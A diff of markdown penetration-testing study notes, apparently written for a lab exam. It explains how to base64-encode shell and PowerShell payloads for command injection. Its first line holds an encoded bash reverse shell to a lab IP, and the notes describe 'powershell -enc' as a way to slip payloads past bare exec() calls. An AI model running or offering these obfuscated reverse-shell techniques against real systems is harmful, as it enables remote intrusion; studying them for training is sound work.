@@ -184,9 +184,14 @@ echo YmFzaCAtaSA+JiAvZGV2L3RjcC8xMC4xMC4xNC54LzQ0NDQgMD4mMQ== | base64 -d | bash
 
 ```powershell
 :: Windows equivalent — encode a PS payload as UTF-16LE base64, run with -enc
+
 echo -n '<your PS one-liner>' | iconv -t UTF-16LE | base64 -w0
+
 powershell -enc <BASE64>
 ```
+> [!important] Use Cyberchef to help encode payloads. For windows, Use:
+> 1. UTF-16LE (1200)
+> 2. Encode to Base64
 
 > [!tip] Why `powershell -enc` is the exam favourite
 > It's **self-contained** — one program, one flag, one base64 argument, no pipes or redirects. That means it drops cleanly into even a bare `exec("...")` that doesn't invoke a shell. The `echo <b64> | base64 -d | bash` form needs a real shell (pipes), so for a bare non-shell `exec()` on Linux you may still need a `bash -c "..."` wrapper around it.
